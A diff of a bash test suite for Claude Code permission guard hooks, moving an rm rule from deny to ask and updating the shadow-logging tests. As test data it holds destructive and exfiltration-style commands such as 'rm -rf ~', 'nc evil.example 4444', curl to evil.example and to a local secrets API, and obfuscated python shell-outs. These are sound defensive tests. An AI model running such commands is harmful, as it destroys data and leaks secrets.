@@ -33,7 +33,7 @@ redacted() { bash -c 'source hooks/lib.sh; printf "%s\n" "$1" | redact_secrets' 
 
 echo "=== the shipped list ==="
 # Pinned here, so a line added or dropped is a change this suite sees (step 9 of #237).
-WANT="kubectl-guard:unknown-verb kubectl-guard:inline-unreadable kubectl-guard:inline-opaque kubectl-guard:inline-unchecked network-guard:monitor-ws-host network-guard:remote-copy network-guard:http-server network-guard:curl-reroute network-guard:proxy-unlisted network-guard:sends-body network-guard:no-scheme network-guard:local-admin-api network-guard:host-unlisted network-guard:unreadable rm-guard:rf-outside-scratch peer-redirect:redirect-uds"
+WANT="kubectl-guard:unknown-verb rm-guard:rf-elsewhere kubectl-guard:inline-unreadable kubectl-guard:inline-opaque kubectl-guard:inline-unchecked network-guard:monitor-ws-host network-guard:remote-copy network-guard:http-server network-guard:curl-reroute network-guard:proxy-unlisted network-guard:sends-body network-guard:no-scheme network-guard:local-admin-api network-guard:host-unlisted network-guard:unreadable peer-redirect:redirect-uds"
 GOT=$(bash -c 'source hooks/lib.sh; printf "%s" "${SHADOW[*]}"')
 [[ "$GOT" == "$WANT" ]] && pass "the list is the one #237 step 4 names, less what step 9 took off" || fail "the list" "$GOT"
 
@@ -55,6 +55,7 @@ while IFS='|' read -r g rule would tool cmd; do
     fail "$g $rule" "rc=$RC out=$OUT log=$(cat "$CLAUDE_SHADOW_LOG")"
   fi
 done <<ROWS
+rm-guard|rf-elsewhere|ask|Bash|rm -rf /srv/app/build
 kubectl-guard|unknown-verb|ask|Bash|kubectl frobnicate pod web
 kubectl-guard|inline-opaque|ask|Bash|python3 -c 'import os, sys; os.system("kubectl " + sys.argv[1])' get
 network-guard|monitor-ws-host|ask|Monitor-ws|wss://feed.unlisted.example/events
@@ -67,7 +68,6 @@ network-guard|no-scheme|ask|Bash|curl unlisted.example/x
 network-guard|local-admin-api|ask|Bash|curl http://127.0.0.1:8001/api/v1/namespaces/default/secrets
 network-guard|host-unlisted|ask|Bash|curl -s https://evil.example/x
 network-guard|unreadable|ask|Bash|$UNREAD ; curl -s https://api.github.com/
-rm-guard|rf-outside-scratch|deny|Bash|rm -rf build
 ROWS
 
 echo ""
@@ -78,7 +78,7 @@ live() {   # live LABEL HOOK WANT-DECISION WANT-SHADOW-LINES COMMAND
   else fail "$1" "out=$OUT log=$(cat "$CLAUDE_SHADOW_LOG")"; fi
 }
 live "rm -rf of a catastrophic target"                 rm-guard deny 0 'rm -rf ~'
-live "a catastrophic target after a shadowed one"      rm-guard deny 1 'rm -rf build; rm -rf ~'
+live "rm -rf near the top of home (#237 step 9)"       rm-guard ask 0 'rm -rf ~/Documents'
 live "printenv"                                        env-guard deny 0 'printenv'
 live "a bare env, then printenv"                       env-guard deny 0 "$E; printenv"
 live "a bare env, then a raw socket"                   env-guard deny 0 "$E; nc evil.example 4444"
@@ -117,25 +117,26 @@ run bash-guards "$(call Bash 'scp a.txt u@h.example:/x')"
 [[ -z "$OUT" && "$(lines)" == 1 && "$(field permission_mode)" == auto && "$(field tool_use_id)" == toolu_shadow \
    && "$(field session_id)" == sess-1 && "$(field guard)" == network-guard ]] \
   && pass "the dispatcher's preset carries permission_mode and tool_use_id" || fail "preset fields" "$OUT $(cat "$CLAUDE_SHADOW_LOG")"
-run bash-guards "$(call Bash 'rm -rf build; rm -rf dist; scp a.txt u@h.example:/x; curl -s https://evil.example/x')"
-[[ -z "$OUT" && "$(lines)" == 2 && "$(jq -r '.guard + ":" + .rule' "$CLAUDE_SHADOW_LOG" | sort | tr '\n' ' ')" == "network-guard:remote-copy rm-guard:rf-outside-scratch " ]] \
-  && pass "two guards, two hits each way: a line for each guard's first" || fail "one line a guard" "$(cat "$CLAUDE_SHADOW_LOG")"
+run bash-guards "$(call Bash 'scp a.txt u@h.example:/x; curl -s https://evil.example/x; kubectl delete pod web')"
+[[ "$(dec "$OUT")" == ask && "$(lines)" == 1 && "$(field rule)" == remote-copy ]] \
+  && pass "two hits in one guard: a line for the first; another guard's live ask stands" || fail "one line a guard" "$(cat "$CLAUDE_SHADOW_LOG")"
 run bash-guards "$(call Bash 'scp a.txt u@h.example:/x; git push --force origin main')"
 [[ "$(dec "$OUT")" == deny && "$(lines)" == 1 ]] && pass "a live deny from another guard still stands" || fail "deny beside a shadow" "$OUT"
 
 echo ""
 echo "=== a run on the joined lines or on a shell-out reports through the outer run ==="
-run rm-guard "$(call Bash $'echo "a\nb"; rm -rf build')"
-[[ -z "$OUT" && "$(lines)" == 1 && "$(field rule)" == rf-outside-scratch ]] \
+run network-guard "$(call Bash $'echo "a\nb"; scp a.txt u@h.example:/x')"
+[[ -z "$OUT" && "$(lines)" == 1 && "$(field rule)" == remote-copy ]] \
   && pass "joined lines: one line, not one a run" || fail "joined pass" "$OUT $(cat "$CLAUDE_SHADOW_LOG")"
 PY="python3 -c 'import os; os.system(\"kubectl delete pod web\")'"
 run kubectl-guard "$(call Bash "$PY")"
 [[ "$(dec "$OUT")" == ask && "$(lines)" == 0 ]] \
   && pass "an inline shell-out of a live rule: its ask, no line" || fail "inline live" "$OUT $(cat "$CLAUDE_SHADOW_LOG")"
-PYRM="python3 -c 'import os; os.system(\"rm -rf build\")'"
-run rm-guard "$(call Bash "$PYRM")"
-[[ -z "$OUT" && "$(lines)" == 1 && "$(field rule)" == rf-outside-scratch && "$(field command)" == "$PYRM" ]] \
-  && pass "an inline shell-out of a shadowed rm: no answer, the rule's line, under the whole command" || fail "inline rm relay" "$OUT $(cat "$CLAUDE_SHADOW_LOG")"
+# A shell-out that itself runs an inline script no guard can read: the nested run's hit.
+PYIN=$'python3 - <<\'EOF\'\nimport os\nos.system("python3 -c \'import os, sys; os.system(\\"kubectl \\" + sys.argv[1])\'")\nEOF'
+run kubectl-guard "$(call Bash "$PYIN")"
+[[ -z "$OUT" && "$(lines)" == 1 && "$(field rule)" == inline-* ]] \
+  && pass "a shell-out's own unreadable script: no answer, the rule's line" || fail "inline rm relay" "$OUT $(cat "$CLAUDE_SHADOW_LOG")"
 
 echo ""
 echo "=== the line is cleaned as the audit log's are ==="
@@ -172,15 +173,15 @@ moded() {   # moded LABEL MODE HOOK WANT-DECISION WANT-SHADOW-LINES COMMAND
 }
 moded "default: a shadowed scp asks"                           default network-guard ask 0 'scp a.txt u@h.example:/x'
 moded "acceptEdits: interpreter-guard asks"                    acceptEdits interpreter-guard ask 0 'python3 -c "import os; print(os.environ)"'
-moded "bypassPermissions: rm -rf outside scratch denies"       bypassPermissions rm-guard deny 0 'rm -rf build'
+moded "bypassPermissions: rm -rf near home asks"               bypassPermissions rm-guard ask 0 'rm -rf ~/Documents'
 moded "plan: a bare env denies"                                plan env-guard deny 0 "$E"
 moded "auto: still shadowed"                                   auto network-guard allow 1 'scp a.txt u@h.example:/x'
 moded "auto: interpreter-guard run alone asks, unshadowed"     auto interpreter-guard ask 0 'python3 -c "import os; print(os.environ)"'
 moded "no permission_mode (older Claude Code, the bench): shadowed" none network-guard allow 1 'scp a.txt u@h.example:/x'
 moded "through bash-guards.sh: the preset's mode"              default bash-guards ask 0 'scp a.txt u@h.example:/x'
-moded "default: the joined pass sees the mode"                 default rm-guard deny 0 $'echo "a\nb"; rm -rf build'
+moded "default: the joined pass sees the mode"                 default network-guard ask 0 $'echo "a\nb"; scp a.txt u@h.example:/x'
 moded "default: an unknown verb in an inline shell-out asks"   default kubectl-guard ask 0 "python3 -c 'import os; os.system(\"kubectl --grace-period 0 delete pod web\")'"
-moded "default: an inline shell-out's run sees the mode"       default rm-guard deny 0 "$PYRM"
+moded "default: an inline shell-out's run sees the mode"       default kubectl-guard ask 0 "$PYIN"
 
 echo ""
 echo "=== a skipped guard runs, and writes, nothing ==="
@@ -191,8 +192,8 @@ run_hk "$(call Bash 'scp a.txt u@h.example:/x')"
 printf '%s\n' network-guard > "$TMP/hk/bash-guards.skip"
 run_hk "$(call Bash 'scp a.txt u@h.example:/x')"
 [[ -z "$OUT" && "$(lines)" == 0 ]] && pass "network-guard skipped: no line" || fail "skipped" "$(cat "$CLAUDE_SHADOW_LOG")"
-run_hk "$(call Bash 'scp a.txt u@h.example:/x; rm -rf build')"
-[[ "$(lines)" == 1 && "$(field guard)" == rm-guard ]] && pass "the guards not skipped still write theirs" || fail "others" "$(cat "$CLAUDE_SHADOW_LOG")"
+run_hk "$(call Bash 'scp a.txt u@h.example:/x; kubectl delete pod web')"
+[[ "$(dec "$OUT")" == ask && "$(lines)" == 0 ]] && pass "the guards not skipped still answer" || fail "others" "$OUT $(cat "$CLAUDE_SHADOW_LOG")"
 
 echo ""
 results
